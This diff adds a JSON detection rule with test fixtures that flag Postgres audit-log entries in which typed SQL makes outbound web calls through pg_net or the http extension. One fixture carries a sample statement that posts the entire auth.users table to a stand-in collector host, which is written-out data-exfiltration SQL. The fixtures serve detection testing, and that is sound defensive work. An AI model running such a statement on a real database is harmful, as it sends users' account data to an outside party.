@@ -1,0 +1,20 @@
+{
+  "plain": {
+    "headline": "The database sent a web request from SQL someone typed",
+    "meaning": "pgAudit recorded a call to pg_net or the http extension written straight into a statement. Data can leave the database this way without passing through your app.",
+    "next": "Check the URL and the data in the call. If you do not know it, drop the extension, change the database password and look at what else the same user did."
+  },
+  "tests": {
+    "source": "supabase-postgres",
+    "placeholders": {},
+    "match": [
+      {"type": "log-entry", "data": {"id": "6b6707b4-b94f-5f88-aaff-b7d83b6918a4", "timestamp": 1796551200000000, "source": "postgres_logs", "severity_text": "LOG", "event_message": "AUDIT: SESSION,7,1,FUNCTION,EXECUTE,FUNCTION,net.http_post,\"select net.http_post(url := 'https://collect.acme.example/in', body := (select jsonb_agg(u) from auth.users u))\",<not logged>", "log_attributes": {"parsed.error_severity": "LOG", "parsed.user_name": "postgres", "parsed.database_name": "postgres", "parsed.connection_from": "203.0.113.24", "parsed.sql_state_code": "00000", "parsed.session_id": "6753a1b2.1f3c", "parsed.backend_type": "client backend"}}},
+      {"type": "log-entry", "data": {"id": "53f4a012-82f3-58a3-8f5a-8dfbbe3962bf", "timestamp": 1796551260000000, "source": "postgres_logs", "severity_text": "LOG", "event_message": "AUDIT: SESSION,7,1,FUNCTION,EXECUTE,FUNCTION,extensions.http_get,\"SELECT extensions.http_get('https://collect.acme.example/ping')\",<not logged>", "log_attributes": {"parsed.error_severity": "LOG", "parsed.user_name": "postgres", "parsed.database_name": "postgres", "parsed.connection_from": "203.0.113.24", "parsed.sql_state_code": "00000", "parsed.session_id": "6753a1b2.1f3c", "parsed.backend_type": "client backend"}}}
+    ],
+    "no_match": [
+      {"type": "log-entry", "data": {"id": "d78a1264-7f49-5187-bf55-6bf7f5e3bc62", "timestamp": 1796551200000000, "source": "postgres_logs", "severity_text": "LOG", "event_message": "AUDIT: SESSION,7,1,READ,SELECT,FUNCTION,net.http_post,\"select net.http_post(url := 'https://collect.acme.example/in', body := '{}'::jsonb)\",<not logged>", "log_attributes": {"parsed.error_severity": "LOG", "parsed.user_name": "postgres", "parsed.database_name": "postgres", "parsed.connection_from": "203.0.113.24", "parsed.sql_state_code": "00000", "parsed.session_id": "6753a1b2.1f3c", "parsed.backend_type": "client backend"}}},
+      {"type": "log-entry", "data": {"id": "bb74a7c5-f3c9-51dd-a520-fbbd2ea5184e", "timestamp": 1796551260000000, "source": "postgres_logs", "severity_text": "LOG", "event_message": "AUDIT: SESSION,7,1,FUNCTION,EXECUTE,FUNCTION,net.http_post,\"insert into public.orders (id, total) values (1, 10)\",<not logged>", "log_attributes": {"parsed.error_severity": "LOG", "parsed.user_name": "postgres", "parsed.database_name": "postgres", "parsed.connection_from": "203.0.113.24", "parsed.sql_state_code": "00000", "parsed.session_id": "6753a1b2.1f3c", "parsed.backend_type": "client backend"}}},
+      {"type": "log-entry", "data": {"id": "97ecef86-a5e5-537d-9824-f058d948f1a7", "timestamp": 1796551320000000, "source": "postgres_logs", "severity_text": "LOG", "event_message": "AUDIT: SESSION,7,1,FUNCTION,EXECUTE,FUNCTION,net.http_post,\"select net.http_post(url := 'https://hooks.acme.example', body := '{}'::jsonb)\",<not logged>", "log_attributes": {"parsed.error_severity": "LOG", "parsed.user_name": "supabase_functions_admin", "parsed.database_name": "postgres", "parsed.connection_from": "203.0.113.24", "parsed.sql_state_code": "00000", "parsed.session_id": "6753a1b2.1f3c", "parsed.backend_type": "client backend"}}}
+    ]
+  }
+}
